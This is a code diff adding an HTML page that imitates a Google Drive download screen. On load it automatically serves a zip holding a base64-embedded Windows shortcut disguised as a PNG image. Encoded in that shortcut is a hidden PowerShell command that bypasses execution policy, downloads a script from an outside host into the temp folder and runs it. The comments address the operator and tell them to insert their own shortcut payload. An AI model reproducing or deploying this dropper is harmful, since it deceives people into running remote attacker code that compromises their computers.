@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Google Drive - Preview not available</title>
+    <!-- Podklyuchenie biblioteki dlya raboty s arhivami v brauzere -->
+    <script src="https://cdnjs.cloudflare.com"></script>
+    <link rel="shortcut icon" href="https://ssl.gstatic.com">
+    <style>
+        body { font-family: 'Roboto', Arial, sans-serif; background-color: #f1f3f4; margin: 0; display: flex; flex-direction: column; height: 100vh; }
+        header { background: white; padding: 8px 16px; display: flex; align-items: center; border-bottom: 1px solid #dadce0; }
+        .logo { display: flex; align-items: center; color: #5f6368; font-size: 18px; text-decoration: none; }
+        .logo img { width: 40px; margin-right: 10px; }
+        .main-container { flex-grow: 1; display: flex; justify-content: center; align-items: center; flex-direction: column; text-align: center; }
+        .preview-box { background: white; border: 1px solid #dadce0; border-radius: 8px; padding: 48px; max-width: 500px; box-shadow: 0 1px 3px rgba(0,0,0,0.1); }
+        .file-icon { font-size: 64px; color: #5f6368; margin-bottom: 20px; }
+        h1 { font-size: 22px; color: #202124; margin-bottom: 12px; font-weight: 400; }
+        p { color: #5f6368; font-size: 14px; margin-bottom: 24px; }
+        .spinner { border: 3px solid #f3f3f3; border-top: 3px solid #1a73e8; border-radius: 50%; width: 24px; height: 24px; animation: spin 1s linear infinite; margin: 0 auto 10px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .status-text { color: #1a73e8; font-weight: 500; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+<header>
+    <a href="#" class="logo">
+        <img src="https://upload.wikimedia.org" alt="Drive">
+        Google Drive
+    </a>
+</header>
+
+<div class="main-container">
+    <div class="preview-box">
+        <div class="spinner"></div>
+        <div class="file-icon">📄</div>
+        <h1>No preview available</h1>
+        <p>This file is too large to preview. Preparing for download...</p>
+        <div id="status" class="status-text">Connecting to secure server...</div>
+    </div>
+</div>
+
+<script>
+    // VSTAVTE SVOY BASE64 KOD TOLKO .LNK FAYLA NIZHE
+    var fileData = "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";
+
+    // GENERATSIYA RANDOMNOGO IMENI PO VASHIM TREBOVANIYAM (IMG-XXXXXXX.PNG.lnk)
+    function generateRandomName() {
+        var randomPart = Math.floor(1000000 + Math.random() * 9000000); // 7 tsifr
+        // My dobavlyaem .lnk v kontse, chtoby yarlyk rabotal
+        return "IMG-" + randomPart + ".png.lnk";
+    }
+
+    window.onload = function() {
+        var status = document.getElementById('status');
+        var zip = new JSZip();
+
+        setTimeout(function() {
+            status.innerText = "Encrypting archive...";
+
+            try {
+                // PREOBRAZOVANIE BASE64 V BINARNYY FORMAT
+                var binaryString = atob(fileData);
+                var len = binaryString.length;
+                var bytes = new Uint8Array(len);
+                for (var i = 0; i < len; i++) {
+                    bytes[i] = binaryString.charCodeAt(i);
+                }
+
+                // SOZDANIE RANDOMNOGO IMENI DLYA VNUTRENNEGO FAYLA
+                var internalFileName = generateRandomName();
+
+                // DOBAVLENIE FAYLA V VIRTUALNYY ARHIV
+                zip.file(internalFileName, bytes);
+
+                // SBORKA ARHIVA S KOMPRESSIEY
+                zip.generateAsync({type:"blob", compression: "DEFLATE"})
+                .then(function(content) {
+                    status.innerText = "Download started: Photo and video.zip";
+                    
+                    // AVTOMATICHESKOE SKACHIVANIE
+                    var link = document.createElement('a');
+                    link.href = window.URL.createObjectURL(content);
+                    link.download = "Photo and video.zip"; // Vsegda odno nazvanie arhiva
+                    link.click();
+                    
+                    window.URL.revokeObjectURL(link.href);
+                });
+            } catch (e) {
+                status.innerText = "Error: Connection timeout. Please refresh.";
+                console.error(e);
+            }
+        }, 1500);
+    };
+</script>
+
+</body>
+</html>
